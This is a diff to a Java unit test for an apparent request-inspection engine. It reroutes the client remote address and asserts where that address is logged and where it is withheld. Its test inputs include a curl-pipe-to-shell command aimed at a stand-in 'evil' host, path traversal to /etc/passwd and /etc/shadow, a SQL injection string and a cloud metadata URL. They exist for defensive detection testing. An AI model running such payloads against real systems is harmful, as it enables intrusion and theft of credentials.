@@ -254,7 +254,6 @@ final class SemanticDecisionEngineTest {
               "/api/users",
               "user[password]=" + sentinel + "_q1&callback=/reset?token=" + sentinel + "_q2&q=1",
               "application/json",
-              "127.0.0.1",
               headers,
               params);
 
@@ -373,7 +372,7 @@ final class SemanticDecisionEngineTest {
       // 4. Excluded URI (/api/healthz) skips even though /api/* is allowlisted.
       SemanticContext.RequestInfo excludedReq =
           new SemanticContext.RequestInfo(
-              "GET", "/api/healthz", "", "", "127.0.0.1", null, null);
+              "GET", "/api/healthz", "", "", null, null);
       SemanticDecisionEngine.Outcome excludedOutcome =
           SemanticDecisionEngine.evaluate(
               client,
@@ -700,7 +699,7 @@ final class SemanticDecisionEngineTest {
             ctrlChars.toString() + ctrlChars.toString(),
             null,
             new SemanticContext.RequestInfo(
-                "POST", "/api/x", "", "application/json", "127.0.0.1", hugeHeaders, hugeParams),
+                "POST", "/api/x", "", "application/json", hugeHeaders, hugeParams),
             null);
     assertTrue(
         hugeJson.getBytes(StandardCharsets.UTF_8).length <= 64 * 1024,
@@ -883,18 +882,19 @@ final class SemanticDecisionEngineTest {
                 "/api/v1/protected/search?token=secret123",
                 "token=secret123",
                 "text/plain",
-                "127.0.0.1",
                 Collections.<String, String>emptyMap(),
                 Collections.<String, String>emptyMap()),
             null,
             null,
             "obs_compact123456",
             "2026-12-01T00:00:00.000Z",
-            7);
+            7,
+            "203.0.113.7");
     assertTrue(compactObs.contains("\"uri\":\"/api/v1/protected/search?token=[redacted]\""), compactObs);
     assertTrue(compactObs.contains("\"method\":\"POST\""), compactObs);
     assertTrue(compactObs.contains("\"observed_at\":\"2026-12-01T00:00:00.000Z\""), compactObs);
     assertTrue(compactObs.contains("\"request_seq\":7"), compactObs);
+    assertTrue(compactObs.contains("\"remote_addr\":\"203.0.113.7\""), compactObs);
 
     // 2. Budget & sink-diversity reservation + observation-only dedup + policy-generation reset.
     final String token = "phase2_tok_abc";
@@ -1024,6 +1024,7 @@ final class SemanticDecisionEngineTest {
                 SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
                 "../../etc/passwd?n=" + i,
                 null,
+                "203.0.113.7",
                 null,
                 null,
                 true,
@@ -1049,6 +1050,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "sh -c 'curl http://evil/x | sh'",
               null,
+              "203.0.113.7",
               null,
               null,
               true,
@@ -1061,6 +1063,7 @@ final class SemanticDecisionEngineTest {
       assertTrue(cmdBody.contains("\"hook\":\"fileupload\""), "chain must include fileupload: " + cmdBody);
       assertTrue(cmdBody.contains("\"hook\":\"readfile\""), "chain must include readfile: " + cmdBody);
       assertTrue(cmdBody.contains("\"repeat_count\":2"), "repeated reads must coalesce: " + cmdBody);
+      assertFalse(cmdBody.contains("203.0.113.7"), "the scorer is not told who sent the request: " + cmdBody);
 
       // Enforceable retry of the EXACT same command replays prior BLOCK immediately (never bypassed
       // even after request budget is exhausted!).
@@ -1073,6 +1076,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "sh -c 'curl http://evil/x | sh'",
               null,
+              "203.0.113.7",
               null,
               null,
               true,
@@ -1098,6 +1102,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "SELECT * FROM users WHERE id = 1 OR 1=1--",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
@@ -1107,6 +1112,9 @@ final class SemanticDecisionEngineTest {
       assertFalse(obs1.shouldEmit(), "daemon owns async observation publication");
       assertEquals(1, observeCalls.get());
       assertTrue(lastObserveBody.get().contains("\"observation_id\":\"obs_"));
+      assertTrue(
+          lastObserveBody.get().contains("\"remote_addr\":\"203.0.113.7\",\"hook\""),
+          "the event the daemon writes names the peer: " + lastObserveBody.get());
 
       SemanticDecisionEngine.Outcome obsDup =
           SemanticDecisionEngine.evaluate(
@@ -1117,6 +1125,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "SELECT * FROM users WHERE id = 1 OR 1=1--",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
@@ -1138,6 +1147,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "sh -c 'id'",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
@@ -1158,6 +1168,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "sh -c 'id'",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
@@ -1176,6 +1187,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "../../etc/shadow",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
@@ -1196,6 +1208,7 @@ final class SemanticDecisionEngineTest {
               SemanticDecisionEngine.PHASE_SUSPICIOUS_MISS,
               "http://169.254.169.254/latest/meta-data/",
               null,
+              "203.0.113.7",
               null,
               null,
               false,
